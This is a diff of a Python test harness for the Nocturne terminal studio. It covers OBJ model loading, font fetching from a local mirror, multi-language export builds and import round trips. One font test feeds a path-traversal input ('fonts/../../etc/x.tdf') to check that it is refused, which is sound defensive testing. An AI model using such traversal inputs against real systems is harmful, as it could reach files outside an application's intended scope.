@@ -12,6 +12,7 @@ and anything else the session wrote, and fails with a reason.
 import argparse
 import json
 import os
+import re
 import shutil
 import subprocess
 import sys
@@ -169,7 +170,9 @@ def every_kind_plan(source):
     items = starters(source)
     plan, counts = [], {}
     for i, st in enumerate(items):
-        query = next(q for q in (st['label'], st['hint'].rstrip('.'), st['hint']) if shelf_first(items, q) == i)
+        phrase = next(q for q in (st['label'], st['hint'].rstrip('.'), st['hint']) if shelf_first(items, q) == i)
+        # Stop typing once Enter will select this starter. Each keystroke draws the whole scene.
+        query = next(phrase[:n] for n in range(1, len(phrase) + 1) if shelf_first(items, phrase[:n]) == i)
         stem = st['op'].replace('-', '')
         counts[stem] = counts.get(stem, 0) + 1
         w, h = min(st['width'], 96), min(st['height'], 28)
@@ -183,9 +186,9 @@ def script_every_kind(source):
     lines = ['# size 170x50', '# Every material: found with the shelf filter, placed at the centre,',
              '# dragged right 6 and down 3, then made a cell wider and taller.', 'wait 200']
     for step in every_kind_plan(source):
-        lines += ['key /', f'text {step["query"]}', 'key enter', 'wait 150', 'drag 113 22 119 25 200',
-                  'key right shift', 'key down shift', 'wait 50']
-    lines += ['wait 1500', 'dump every_kind.cells', 'key s ctrl']
+        lines += ['key /', f'text {step["query"]}', 'key enter', 'drag 113 22 119 25 66',
+                  'key right shift', 'key down shift']
+    lines.append('key s ctrl')
     return '\n'.join(lines) + '\n'
 
 
@@ -459,63 +462,1691 @@ def check_gallery_sample(work, out):
     expect(root['id'] == 'screen' and len(root.get('parts', [])) > 12, f'the orrery is not one piece with all its parts: {root["id"]}, {len(root.get("parts", []))}')
 
 
+# ---- models from OBJ files ------------------------------------------------
+
+def prepare_models(work):
+    """The files the session reads: a small coloured cube, a generated sphere of 3072 faces far from the origin,
+    and the ways a file can be bad."""
+    sys.path.insert(0, HERE)
+    import models
+    with open(os.path.join(work, 'cube.obj'), 'w', newline='') as f:
+        f.write(models.small())
+    text, faces = models.sphere()
+    with open(os.path.join(work, 'sphere.obj'), 'w') as f:
+        f.write(text)
+    for name, (body, _) in models.BAD.items():
+        with open(os.path.join(work, name), 'w') as f:
+            f.write(body)
+    os.makedirs(os.path.join(work, 'folder.obj'), exist_ok=True)
+    with open(os.path.join(work, 'huge.obj'), 'wb') as f:
+        f.write(b'v 0 0 0\n' * (7 * 1024 * 1024 // 8 + 1))
+
+
+MODEL_REFUSALS = [('broken.obj', 'OBJ line 5: a face names a vertex'), ('faceless.obj', 'has no faces'),
+                  ('empty.obj', 'is empty'), ('folder.obj', 'is a folder, not a file'),
+                  ('missing.obj', 'Cannot read'), ('huge.obj', 'files up to 6 MiB')]
+
+
+def script_models(source):
+    lines = ['# size 170x50', '# A Model from the shelf takes cube.obj from its desk row; with nothing selected, a pasted',
+             '# path (as a terminal sends a dragged file) makes a second Model of sphere.obj. Then every bad file.',
+             'wait 200', 'key /', 'text Model', 'key enter', 'wait 300',
+             'click-on from an OBJ file', 'wait 100', 'text cube.obj', 'key enter', 'wait 600', 'dump cube.cells',
+             'drag 113 22 97 15 200', 'wait 100', 'key escape', 'key escape', 'wait 200',
+             "paste '" + "sphere.obj" + "'", 'wait 600', 'drag 113 22 129 30 200', 'wait 600', 'dump sphere.cells']
+    for name, _ in MODEL_REFUSALS:
+        lines += [f'paste {name}', 'wait 150', f'dump refused-{name}.cells']
+    lines += ['key s ctrl', 'wait 300']
+    return '\n'.join(lines) + '\n'
+
+
+def stage_glyphs(grid, left=40):
+    """Cells with a glyph on the stage, right of the bar."""
+    return sum(1 for (x, y), (c, _, _) in grid.items() if x >= left and 4 <= y < 44 and c not in (32, 0x2580))
+
+
+def check_models(work, out):
+    import base64
+    status = lambda name: text(cells(os.path.join(work, name)), size(cells(os.path.join(work, name)))[1] - 1)
+    expect('cube.obj: 8 vertices, 6 faces' in status('cube.cells'), f'the cube did not load: {status("cube.cells")}')
+    expect('sphere.obj: 3136 vertices, 3072 faces' in status('sphere.cells'), f'the sphere did not load: {status("sphere.cells")}')
+    cube, sphere = cells(os.path.join(work, 'cube.cells')), cells(os.path.join(work, 'sphere.cells'))
+    expect(stage_glyphs(cube) > 60, f'the cube draws {stage_glyphs(cube)} cells')
+    # The sphere was dragged to the lower right of the canvas: it draws there, in braille.
+    below = sum(1 for (x, y), (c, _, _) in sphere.items() if x >= 100 and 20 <= y < 44 and 0x2800 < c <= 0x28ff)
+    expect(below > 40, f'the sphere draws {below} cells where it was placed')
+    colours = {fg for (x, y), (c, fg, _) in cube.items() if x >= 40 and 4 <= y < 44 and 0x2800 <= c <= 0x28ff}
+    expect(len(colours) > 8, f'the cube shows {len(colours)} colours, not its vertex colours')
+    for name, says in MODEL_REFUSALS:
+        line = status(f'refused-{name}.cells')
+        expect(says in line, f'{name}: the status says "{line.strip()}", not "{says}"')
+    doc = project(work)
+    models = [e for e in doc['elements'] if e['op'] == 'model-view']
+    expect(len(models) == 2, f'{len(models)} models were saved')
+    for model, name in zip(models, ('cube.obj', 'sphere.obj')):
+        expect(model['fields'].get('distance') == 0, f'{model["id"]}: the camera does not fit (distance {model["fields"].get("distance")})')
+        mesh = next((p for p in model.get('parts', []) if p.get('id') == model['fields']['mesh']), None)
+        expect(mesh and 'objBase64' in mesh and 'obj' not in mesh, f'{model["id"]}: no objBase64 mesh part: {mesh and list(mesh)}')
+        with open(os.path.join(work, name), 'rb') as f:
+            expect(base64.b64decode(mesh['objBase64']) == f.read(), f'{model["id"]}: the saved mesh is not {name}')
+    # Every export carries it: the scene document holds the file, and the C program draws the Studio's frame.
+    saved = os.path.join(library(work), 'untitled.nocturne.json')
+    target = os.path.join(work, 'export')
+    step([STUDIO, saved, '--export', target], work, ENV, 'export')
+    with open(os.path.join(target, 'scene.json')) as f:
+        expect(f.read().count('objBase64') == 2, 'the exported scene document does not hold both meshes')
+    for language in ('rust', 'go', 'python', 'typescript'):
+        main = {'rust': 'rust/src/main.rs', 'go': 'go/main.go', 'python': 'python/main.py', 'typescript': 'typescript/main.ts'}[language]
+        with open(os.path.join(target, main)) as f:
+            expect(f.read().count('objBase64') == 2, f'the {language} program does not hold both meshes')
+    if PREFIX:
+        studio_cells = os.path.join(work, 'models-studio.cells')
+        step([STUDIO, saved, '--scene-dump', studio_cells, '--scene-seconds', '1.5'], work, ENV, 'Studio frame')
+        command, _ = build_c(None, target, dict(ENV))
+        got = os.path.join(work, 'models-c.cells')
+        step(command + ['--seconds', '1.5', '--dump', got], target, ENV, 'the C program')
+        with open(studio_cells) as a, open(got) as b:
+            expect(a.read() == b.read(), 'the exported C program does not draw the Studio\'s frame of the models')
+
+
+# ---- TheDraw fonts by their path in the tdfiglet collection --------------------
+
+class Mirror:
+    """A local stand-in for GitHub's raw file host: serves a directory, counting the requests, so no test needs
+    the network."""
+    def __init__(self, root):
+        import http.server, threading
+        self.requests = []
+        mirror = self
+
+        class Handler(http.server.SimpleHTTPRequestHandler):
+            def __init__(self, *args, **kwargs):
+                super().__init__(*args, directory=root, **kwargs)
+
+            def log_message(self, *args):
+                mirror.requests.append(self.path)
+
+        self.server = http.server.ThreadingHTTPServer(('127.0.0.1', 0), Handler)
+        self.port = self.server.server_address[1]
+        threading.Thread(target=self.server.serve_forever, daemon=True).start()
+
+    def close(self):
+        self.server.shutdown()
+        self.server.server_close()
+
+
+MIRROR = None
+
+
+def prepare_fonts(work):
+    global MIRROR
+    sys.path.insert(0, HERE)
+    import fonts_synthetic
+    with open(os.path.join(work, 'lab.tdf'), 'wb') as f:
+        f.write(fonts_synthetic.tdf_file('Lab'))
+    for folder, name, title in (('mirror/fonts', 'fraktur.tdf', 'Fraktur'), ('mirror/unused-fonts', 'fa!-#2.tdf', 'Hash'),
+                                ('clone/fonts', '1911.tdf', 'Clone')):
+        os.makedirs(os.path.join(work, folder), exist_ok=True)
+        with open(os.path.join(work, folder, name), 'wb') as f:
+            f.write(fonts_synthetic.tdf_file(title))
+    MIRROR = Mirror(os.path.join(work, 'mirror'))
+    ENV['NOCTURNE_TDFIGLET_URL'] = f'http://127.0.0.1:{MIRROR.port}/'
+
+
+FONT_SESSION = [
+    # A file on disk, pasted as a terminal pastes a dragged one.
+    ('paste lab.tdf', 'made from'),
+    # A collection path, fetched once from the mirror (a name with # in it is sent as %23) and kept.
+    ('paste unused-fonts/fa!-#2.tdf', 'unused-fonts/fa!-#2.tdf read into'),
+    # One the collection does not have.
+    ('paste fonts/no-such-font.tdf', 'The tdfiglet collection has no fonts/no-such-font.tdf'),
+]
+
+
+def script_fonts(source):
+    lines = ['# size 170x50', '# TheDraw fonts: a file, collection paths fetched from a local mirror, the searchable list.', 'wait 200']
+    for k, (step_text, _) in enumerate(FONT_SESSION):
+        # Nothing selected: each makes a font of its own.
+        lines += ['key escape', 'key escape', 'wait 100', step_text, 'wait 300', f'dump font-{k}.cells']
+    # The font made from lab.tdf is selected: its desk offers the collection, searchable; fraktur is picked.
+    lines += ['key escape', 'wait 100', 'paste lab.tdf', 'wait 300', 'click-on from tdfiglet\'s fonts', 'wait 300',
+              'text fraktur', 'wait 300', 'dump font-list.cells', 'key enter', 'wait 400', 'dump font-picked.cells',
+              # Again: now from the cache, with no request to the mirror.
+              'paste fonts/fraktur.tdf', 'wait 300', 'dump font-cached.cells', 'key s ctrl', 'wait 300']
+    return '\n'.join(lines) + '\n'
+
+
+def session(work, name, lines, env):
+    path = os.path.join(work, name + '.script')
+    with open(path, 'w') as f:
+        f.write('\n'.join(lines) + '\n')
+    run = subprocess.run([STUDIO, '--size', '170x50', '--script', path], cwd=work, env=env, capture_output=True, text=True, timeout=300)
+    expect(run.returncode == 0, f'{name}: the Studio exited with {run.returncode}: {run.stderr[-800:]}')
+    grid = cells(os.path.join(work, name + '.cells'))
+    return text(grid, size(grid)[1] - 1)
+
+
+def check_fonts(work, out):
+    import base64
+    sys.path.insert(0, HERE)
+    import fonts_synthetic
+    try:
+        status = lambda name: text(cells(os.path.join(work, name)), size(cells(os.path.join(work, name)))[1] - 1)
+        for k, (step_text, says) in enumerate(FONT_SESSION):
+            line = status(f'font-{k}.cells')
+            expect(says in line, f'"{step_text}": the status says "{line.strip()}", not "{says}"')
+        listed = screen(cells(os.path.join(work, 'font-list.cells')))
+        expect('fonts/fraktur.tdf' in listed and 'unused-fonts/fraktur2.tdf' in listed, 'the searchable list does not show the fraktur fonts')
+        expect('fonts/1911.tdf' not in listed, 'the list is not filtered by what was typed')
+        expect('fonts/fraktur.tdf read into' in status('font-picked.cells'), f'picking fraktur: {status("font-picked.cells").strip()}')
+        expect('fonts/fraktur.tdf read into' in status('font-cached.cells'), f'fraktur again: {status("font-cached.cells").strip()}')
+        fetched = [r for r in MIRROR.requests if 'fraktur' in r]
+        expect(len(fetched) == 1, f'fraktur was requested {len(fetched)} times: the cache is not used')
+        expect(any('%23' in r for r in MIRROR.requests), f'the # in a name was not sent as %23: {MIRROR.requests}')
+        cache = os.path.join(work, 'data', 'nocturne', 'tdfiglet', 'fonts', 'fraktur.tdf')
+        expect(os.path.exists(cache), 'the fetched font is not kept in the data directory')
+        # The saved project holds the fonts, and remembers where each came from; the export README names them.
+        doc = project(work)
+        fonts = [c for c in doc['commands'] if c.get('op') == 'tdf-font']
+        expect(len(fonts) == 3, f'{len(fonts)} fonts were saved, not 3')
+        payloads = {base64.b64decode(c['base64']) for c in fonts}
+        for title in ('Lab', 'Hash', 'Fraktur'):
+            expect(fonts_synthetic.tdf_file(title) in payloads, f'the saved project lacks the {title} font')
+        sources = {s['id']: s['from'] for s in doc.get('sources', [])}
+        expect(any('unused-fonts/fa!-#2.tdf from the tdfiglet collection' in v for v in sources.values()), f'sources: {sources}')
+        saved = os.path.join(library(work), 'untitled.nocturne.json')
+        target = os.path.join(work, 'export')
+        step([STUDIO, saved, '--export', target], work, ENV, 'export')
+        with open(os.path.join(target, 'README.md')) as f:
+            readme = f.read()
+        expect('fonts/fraktur.tdf from the tdfiglet collection, https://github.com/arf-io/tdfiglet/blob/master/fonts/fraktur.tdf' in readme,
+               'the export README does not name the font\'s source')
+        # A clone named by NOCTURNE_TDFIGLET is read without the network.
+        before = len(MIRROR.requests)
+        env = dict(ENV, NOCTURNE_TDFIGLET=os.path.join(work, 'clone'))
+        line = session(work, 'clone', ['wait 200', 'paste fonts/1911.tdf', 'wait 300', 'dump clone.cells'], env)
+        expect('fonts/1911.tdf read into' in line and len(MIRROR.requests) == before, f'from the clone: {line.strip()}')
+        line = session(work, 'clone-missing', ['wait 200', 'paste fonts/fraktur.tdf', 'wait 300', 'dump clone-missing.cells'], env)
+        expect('has no fonts/fraktur.tdf' in line, f'missing from the clone: {line.strip()}')
+        # No curl, and no network: each says so.
+        fresh = dict(ENV, XDG_DATA_HOME=os.path.join(work, 'data2'), PATH=os.path.join(work, 'nothing'))
+        line = session(work, 'no-curl', ['wait 200', 'paste fonts/fraktur.tdf', 'wait 300', 'dump no-curl.cells'], fresh)
+        expect('There is no curl on this machine' in line, f'without curl: {line.strip()}')
+        fresh = dict(ENV, XDG_DATA_HOME=os.path.join(work, 'data3'), NOCTURNE_TDFIGLET_URL='http://127.0.0.1:9/')
+        line = session(work, 'offline', ['wait 200', 'paste fonts/fraktur.tdf', 'wait 300', 'dump offline.cells'], fresh)
+        expect('Could not reach 127.0.0.1:9' in line, f'without a network: {line.strip()}')
+        line = session(work, 'escape', ['wait 200', 'paste fonts/../../etc/x.tdf', 'wait 300', 'dump escape.cells'], ENV)
+        expect('Cannot read' in line and len(MIRROR.requests) == before, f'a path leaving the collection: {line.strip()}')
+    finally:
+        MIRROR.close()
+
+
+# ---- exports, built and run in each language ---------------------------------
+
+SKIP = 77           # ctest SKIP_RETURN_CODE: a language whose toolchain is not here
+EXPORT_SECONDS = 2.5
+
+
+class Skipped(Exception):
+    pass
+
+
+def tool(name):
+    found = shutil.which(name)
+    if not found:
+        raise Skipped(f'no {name} on PATH')
+    return found
+
+
+def step(command, cwd, env, what, timeout=1800):
+    run = subprocess.run(command, cwd=cwd, env=env, capture_output=True, text=True, timeout=timeout)
+    expect(run.returncode == 0, f'{what} failed ({run.returncode}):\n{run.stdout[-3000:]}{run.stderr[-3000:]}')
+    return run
+
+
+def dump_cells(path):
+    """The lines of a dump, and how many cells hold a glyph."""
+    with open(path) as f:
+        lines = f.read().splitlines()
+    return lines, sum(1 for line in lines if line.split()[2] != '32')
+
+
+def build_c(root, target, env):
+    build = os.path.join(target, 'c', 'build')
+    step(['cmake', '-S', os.path.join(target, 'c'), '-B', build, f'-DCMAKE_PREFIX_PATH={PREFIX}'], None, env, 'cmake configure')
+    step(['cmake', '--build', build], None, env, 'cmake build')
+    name = next(f for f in os.listdir(build) if os.access(os.path.join(build, f), os.X_OK) and os.path.isfile(os.path.join(build, f)))
+    return [os.path.join(build, name)], None
+
+
+def build_rust(root, target, env):
+    cargo = tool('cargo')
+    crate = os.path.join(target, 'rust')
+    os.symlink(os.path.join(root, 'bindings', 'rust'), os.path.join(crate, 'nocturne-2.0.1'))
+    # The binding's own lock, so an offline build finds every dependency already fetched.
+    shutil.copy(os.path.join(root, 'bindings', 'rust', 'Cargo.lock'), os.path.join(crate, 'Cargo.lock'))
+    cache = os.environ.get('NOCTURNE_STUDIO_TEST_CARGO_TARGET') or os.path.join(os.path.dirname(STUDIO), 'export-cargo')
+    # The session's HOME is a fresh directory: cargo and rustup keep their offline caches in the real one.
+    home = os.environ.get('HOME', '')
+    env = dict(env, NOCTURNE_SDK_PREFIX=PREFIX, CARGO_TARGET_DIR=cache,
+               CARGO_HOME=os.environ.get('CARGO_HOME', os.path.join(home, '.cargo')),
+               RUSTUP_HOME=os.environ.get('RUSTUP_HOME', os.path.join(home, '.rustup')))
+    built = subprocess.run([cargo, 'build', '--offline', '--manifest-path', os.path.join(crate, 'Cargo.toml')], env=env,
+                           capture_output=True, text=True, timeout=1800)
+    if built.returncode and 'offline' in built.stderr and ('no matching package' in built.stderr or 'failed to download' in built.stderr):
+        raise Skipped('the binding\'s crates are not in the offline cargo cache (build bindings/rust once with the network)')
+    expect(built.returncode == 0, f'cargo build failed ({built.returncode}):\n{built.stdout[-3000:]}{built.stderr[-3000:]}')
+    with open(os.path.join(crate, 'Cargo.toml')) as f:
+        name = next(line.split('"')[1] for line in f if line.startswith('name = '))
+    return [os.path.join(cache, 'debug', name)], env
+
+
+def build_go(root, target, env):
+    go = tool('go')
+    module = os.path.join(target, 'go')
+    binding = os.path.join(root, 'bindings', 'go')
+    cache = os.environ.get('NOCTURNE_STUDIO_TEST_GOCACHE') or os.path.join(os.path.dirname(STUDIO), 'export-gocache')
+    env = dict(env, GOFLAGS='-mod=mod', GOPROXY='off', GOCACHE=cache, GOTOOLCHAIN='local')
+    step([go, 'mod', 'edit', f'-replace=github.com/arf-io/nocturne-sdk/bindings/go/v2={binding}'], module, env, 'go mod edit')
+    config = step([go, 'run', './cmd/nocturne-config', '-prefix', PREFIX, '-components', 'posix_host,graph,spatial,simulation'],
+                  binding, env, 'nocturne-config').stdout
+    for line in config.splitlines():
+        if line.startswith('export ') and '=' in line:
+            key, value = line[7:].split('=', 1)
+            env[key] = value.strip().strip("'\"")
+    args = [go, 'build', '-tags', env.get('NOCTURNE_GO_TAGS', '')]
+    if sys.platform == 'darwin':
+        args.append('-ldflags=-extldflags=-Wl,-no_warn_duplicate_libraries')
+    step(args + ['-o', 'program', '.'], module, env, 'go build')
+    gofmt = shutil.which('gofmt')
+    if gofmt:
+        unformatted = step([gofmt, '-l', '.'], module, env, 'gofmt').stdout.split()
+        expect(not unformatted, f'gofmt would change {unformatted}')
+    return [os.path.join(module, 'program')], env
+
+
+def build_python(root, target, env):
+    """A Python with the binding: NOCTURNE_STUDIO_TEST_PYTHON, or a wheel built here when this Python can build one."""
+    python = os.environ.get('NOCTURNE_STUDIO_TEST_PYTHON')
+    if not python:
+        probe = subprocess.run([sys.executable, '-c', 'import cffi, setuptools, wheel'], capture_output=True)
+        if probe.returncode:
+            raise Skipped('no Python with the nocturne binding (set NOCTURNE_STUDIO_TEST_PYTHON) and none with cffi, '
+                          'setuptools and wheel to build it')
+        venv = os.path.join(target, 'venv')
+        step([sys.executable, '-m', 'venv', '--system-site-packages', venv], None, env, 'venv')
+        python = os.path.join(venv, 'bin', 'python')
+        wheels = os.path.join(target, 'wheels')
+        build_env = dict(env, NOCTURNE_SDK_PREFIX=PREFIX, NOCTURNE_PYTHON_COMPONENTS='posix_host,graph,spatial,simulation')
+        step([python, '-m', 'pip', 'wheel', os.path.join(root, 'bindings', 'python'), '--no-deps', '--no-build-isolation',
+              '--no-index', '--wheel-dir', wheels], None, build_env, 'pip wheel')
+        step([python, '-m', 'pip', 'install', '--no-deps', '--no-index'] + [os.path.join(wheels, w) for w in os.listdir(wheels)],
+             None, env, 'pip install')
+    probe = subprocess.run([python, '-c', 'from nocturne.scene import SceneFeeds'], capture_output=True, text=True, env=env)
+    if probe.returncode:
+        raise Skipped(f'{python} has no nocturne binding with SceneFeeds: {probe.stderr.strip()[-200:]}')
+    return [python, os.path.join(target, 'python', 'main.py')], None
+
+
+def build_typescript(root, target, env):
+    node = tool('node')
+    binding = os.path.join(root, 'bindings', 'typescript')
+    wasm = os.path.join(binding, 'dist', 'nocturne.wasm')
+    if not os.path.exists(wasm) or not os.path.exists(os.path.join(binding, 'dist', 'index.js')):
+        raise Skipped('the TypeScript binding is not built (npm run build in bindings/typescript)')
+    with open(os.path.join(binding, 'dist', 'scene.js')) as f:
+        if 'createFeeds' not in f.read():
+            raise Skipped('the TypeScript binding was built before Scene.createFeeds: rebuild it')
+    scope = os.path.join(target, 'typescript', 'node_modules', '@arf-io')
+    os.makedirs(scope)
+    os.symlink(binding, os.path.join(scope, 'nocturne-sdk'))
+    return [node, os.path.join(target, 'typescript', 'main.ts')], None
+
+
+BUILDERS = {'c': build_c, 'rust': build_rust, 'go': build_go, 'python': build_python, 'typescript': build_typescript}
+
+
+def export_language(work, source, language):
+    """Export the Operations sample and a screen made by a script, build the program in one language, run it
+    headless for EXPORT_SECONDS and require its frame to be the Studio's own, cell for cell."""
+    root = os.path.abspath(os.path.join(source, '..', '..', '..'))
+    expect(PREFIX, 'run.py needs --prefix (the installed SDK) for the export tests')
+    # The screen made by hand: placed with the shelf and saved by a scripted session.
+    session = subprocess.run([STUDIO, '--size', '170x50', '--script', os.path.join(source, 'export.script')],
+                             cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    expect(session.returncode == 0, f'the scripted session failed:\n{session.stdout}{session.stderr}')
+    made = os.path.join(library(work), 'untitled.nocturne.json')
+    if not os.path.exists(made):
+        made = os.path.join(work, 'untitled.nocturne.json')
+    expect(os.path.exists(made), 'the scripted session saved nothing')
+    with open(made) as f:
+        ops = [e['op'] for e in json.load(f)['elements']]
+    expect(sorted(ops) == ['content', 'panel-mesh', 'prompt', 'shade'], f'the scripted screen holds {ops}')
+    projects = {'operations': ['--sample', 'operations'], 'made': [made]}
+    for name, args in projects.items():
+        target = os.path.join(work, f'{name}-{language}')
+        step([STUDIO] + args + ['--export', target], work, ENV, f'{name}: export')
+        studio_cells = os.path.join(work, f'{name}-studio.cells')
+        if not os.path.exists(studio_cells):
+            step([STUDIO] + args + ['--scene-dump', studio_cells, '--scene-seconds', str(EXPORT_SECONDS)], work, ENV, f'{name}: Studio frame')
+            early = os.path.join(work, f'{name}-studio-early.cells')
+            step([STUDIO] + args + ['--scene-dump', early, '--scene-seconds', '0.5'], work, ENV, f'{name}: Studio early frame')
+            want, drawn = dump_cells(studio_cells)
+            columns = max(int(line.split()[0]) for line in want) + 1
+            expect(drawn >= columns, f'{name}: the Studio frame draws only {drawn} cells')
+            expect(dump_cells(early)[0] != want, f'{name}: the Studio frame does not change between 0.5 and {EXPORT_SECONDS} s')
+        command, env = BUILDERS[language](root, target, dict(ENV))
+        env = env or ENV
+        got = os.path.join(work, f'{name}-{language}.cells')
+        step(command + ['--seconds', str(EXPORT_SECONDS), '--fps', '30', '--dump', got], target, env, f'{name}: the {language} program', 900)
+        want_lines, _ = dump_cells(studio_cells)
+        got_lines, drawn = dump_cells(got)
+        if got_lines != want_lines:
+            diff = [(a, b) for a, b in zip(want_lines, got_lines) if a != b]
+            raise Failure(f'{name}: the {language} frame differs from the Studio in {len(diff) + abs(len(want_lines) - len(got_lines))} '
+                          f'cells; first: Studio {diff[0][0] if diff else "-"} / {language} {diff[0][1] if diff else "-"}')
+        # Bad input is refused, not guessed at.
+        bad = subprocess.run(command + ['--fps', '0', '--dump', got + '.bad'], cwd=target, env=env, capture_output=True, text=True, timeout=300)
+        expect(bad.returncode == 2 and not os.path.exists(got + '.bad'), f'{name}: the {language} program took --fps 0 ({bad.returncode})')
+        bad = subprocess.run(command + ['--frobnicate'], cwd=target, env=env, capture_output=True, text=True, timeout=300)
+        expect(bad.returncode == 2, f'{name}: the {language} program took an unknown option ({bad.returncode})')
+        print(f'  {name}: {language} frame at {EXPORT_SECONDS} s identical to the Studio\'s ({len(got_lines)} cells, {drawn} with a glyph)')
+
+
+# ---- importing programs -----------------------------------------------------
+
+MAINS = {'c': 'c/main.c', 'rust': 'rust/src/main.rs', 'go': 'go/main.go', 'python': 'python/main.py', 'typescript': 'typescript/main.ts'}
+IMPORT_TIMES = ('0.5', '2.5')
+# Two Gallery screens whose feeds draw the same cells on every run (tidewatch and departures read the machine's
+# clock and load, so two runs of the same screen differ).
+IMPORT_EXAMPLES = ['signal', 'radio']
+
+
+def studio(work, args, what, expect_ok=True):
+    run = subprocess.run([STUDIO] + args, cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    if expect_ok:
+        expect(run.returncode == 0, f'{what}: the Studio exited with {run.returncode}:\n{run.stdout}{run.stderr}')
+    return run
+
+
+def tree_differences(a, b):
+    """Files that are not the same in two directories, by relative path."""
+    found = []
+    names = set()
+    for root, _, files in os.walk(a):
+        names |= {os.path.relpath(os.path.join(root, f), a) for f in files}
+    for root, _, files in os.walk(b):
+        names |= {os.path.relpath(os.path.join(root, f), b) for f in files}
+    for name in sorted(names):
+        x, y = os.path.join(a, name), os.path.join(b, name)
+        if not (os.path.exists(x) and os.path.exists(y)):
+            found.append(name)
+            continue
+        with open(x, 'rb') as f, open(y, 'rb') as g:
+            if f.read() != g.read():
+                found.append(name)
+    return found
+
+
+def made_screen(work, source):
+    """The screen made by hand in a scripted session (export.script), saved; its path."""
+    session = subprocess.run([STUDIO, '--size', '170x50', '--script', os.path.join(source, 'export.script')],
+                             cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    expect(session.returncode == 0, f'the scripted session failed:\n{session.stdout}{session.stderr}')
+    made = os.path.join(library(work), 'untitled.nocturne.json')
+    expect(os.path.exists(made), 'the scripted session saved nothing')
+    return made
+
+
+def without_carry(text):
+    """A program with the project it carries in its comments taken out."""
+    out, inside = [], False
+    for line in text.split('\n'):
+        if 'The Studio project this program was made from' in line:
+            inside = True
+        if not inside:
+            out.append(line)
+        elif 'nocturne-project-base64 end' in line:
+            inside = False
+    return '\n'.join(out)
+
+
+def taken_as_said(report, name, main):
+    """A carried project's note, colour story and timeline length are taken, and the report says each."""
+    expect('colour story' in report and 'timeline length' in report and ', taken' in report,
+           f'{name}: {main}: the report does not say what was taken from the carried project:\n{report}')
+
+
+def import_roundtrip(work, source):
+    """Part one of importing: for the six samples, a screen made by a scripted session and two Gallery screens, the
+    program exported in each language imports to the same project. The Studio's frame of the imported project is the
+    original's, cell for cell, at two times, and exporting it again writes the same files, byte for byte; the report
+    says the note, colour story and timeline length were taken. A Gallery screen's feed is not taken from a program: its project file
+    carries it, opened directly. With the project the program carries taken out, a sample still imports to the same
+    frames from its scene commands, and an edited literal is shown and reported."""
+    made = made_screen(work, source)
+    projects = [(name, ['--sample', name]) for name in SAMPLES] + [('made', [made])] + [(name, ['--sample', name]) for name in IMPORT_EXAMPLES]
+    compared = exports = 0
+    for name, args in projects:
+        out = os.path.join(work, name)
+        studio(work, args + ['--export', out], f'{name}: export')
+        frames = {}
+        for t in IMPORT_TIMES:
+            path = os.path.join(work, f'{name}-{t}.cells')
+            studio(work, args + ['--scene-dump', path, '--scene-seconds', t], f'{name}: frame')
+            with open(path) as f:
+                frames[t] = f.read()
+        expect(frames[IMPORT_TIMES[0]] != frames[IMPORT_TIMES[1]], f'{name}: the frame does not change between {" and ".join(IMPORT_TIMES)} s')
+        example = name in IMPORT_EXAMPLES
+        for language, main in MAINS.items():
+            program = os.path.join(out, main)
+            for t in IMPORT_TIMES:
+                got = os.path.join(work, f'{name}-{language}-{t}.cells')
+                run = studio(work, ['--import', program, '--scene-dump', got, '--scene-seconds', t], f'{name}: import {main}')
+                expect('opened as it was made' in run.stdout, f'{name}: {main} did not open as the project it carries:\n{run.stdout}')
+                if example:
+                    expect(f'the Gallery feed `{name}`' in run.stdout and 'left out' in run.stdout, f'{name}: {main}: the feed was not said to be left out')
+                    continue
+                with open(got) as f:
+                    expect(f.read() == frames[t], f'{name}: the frame of {main} imported differs from the original at {t} s')
+                compared += 1
+            again = os.path.join(work, f'{name}-{language}-again')
+            run = studio(work, ['--import', program, '--export', again], f'{name}: import and export {main}')
+            if not example:
+                different = tree_differences(out, again)
+                expect(not different, f'{name}: exporting {main} imported writes different files: {different}')
+                taken_as_said(run.stdout, name, main)
+                exports += 1
+        if example:
+            # The feed comes back with the project file, opened as it is.
+            for t in IMPORT_TIMES:
+                got = os.path.join(work, f'{name}-project-{t}.cells')
+                studio(work, [os.path.join(out, 'project.json'), '--scene-dump', got, '--scene-seconds', t], f'{name}: project.json')
+                with open(got) as f:
+                    expect(f.read() == frames[t], f'{name}: its project.json, opened, draws another frame at {t} s')
+                compared += 1
+            again = os.path.join(work, f'{name}-project-again')
+            studio(work, [os.path.join(out, 'project.json'), '--export', again], f'{name}: project.json export')
+            different = tree_differences(out, again)
+            expect(not different, f'{name}: exporting its project.json writes different files: {different}')
+            exports += 1
+            print(f'  {name}: five programs open without the feed and say so; its project.json draws its frames and exports the same files')
+        else:
+            print(f'  {name}: five programs import to its frames at {" and ".join(IMPORT_TIMES)} s and export the same files again')
+        if name in SAMPLES:
+            # Without the carried project: read from the scene commands, the same frames.
+            language = list(MAINS)[SAMPLES.index(name) % len(MAINS)]
+            main = MAINS[language]
+            with open(os.path.join(out, main)) as f:
+                bare = without_carry(f.read())
+            expect('nocturne-project-base64' not in bare, f'{name}: the carried project was not taken out of {main}')
+            path = os.path.join(work, f'{name}-bare-{os.path.basename(main)}')
+            with open(path, 'w') as f:
+                f.write(bare)
+            for t in IMPORT_TIMES:
+                got = os.path.join(work, f'{name}-bare-{t}.cells')
+                run = studio(work, ['--import', path, '--scene-dump', got, '--scene-seconds', t], f'{name}: import {main} without its project')
+                expect('opened as it was made' not in run.stdout, f'{name}: a program without its project says it opened as made')
+                with open(got) as f:
+                    expect(f.read() == frames[t], f'{name}: {main} without its project imports to a different frame at {t} s')
+            print(f'    and {language} without the project it carries: the same frames, from its {run.stdout.split(" scene commands")[0].split(": ")[-1]} scene commands')
+    # An edited literal: the change is shown, and the report says the project no longer matches.
+    for language in ('go', 'python'):
+        main = MAINS[language]
+        with open(os.path.join(work, 'logs', main)) as f:
+            text = f.read()
+        expect(text.count('L O G S') == 1, f'logs: {main} does not hold the title once')
+        path = os.path.join(work, f'edited-{os.path.basename(main)}')
+        with open(path, 'w') as f:
+            f.write(text.replace('L O G S', 'L O G X'))
+        got = os.path.join(work, f'edited-{language}.cells')
+        run = studio(work, ['--import', path, '--scene-dump', got, '--scene-seconds', '2.5'], f'logs: edited {main}')
+        expect('does not match its scene' in run.stdout, f'edited {main}: the report does not say the project no longer matches:\n{run.stdout}')
+        expect('L O G X' in screen(cells(got)), f'edited {main}: the edit is not on the screen')
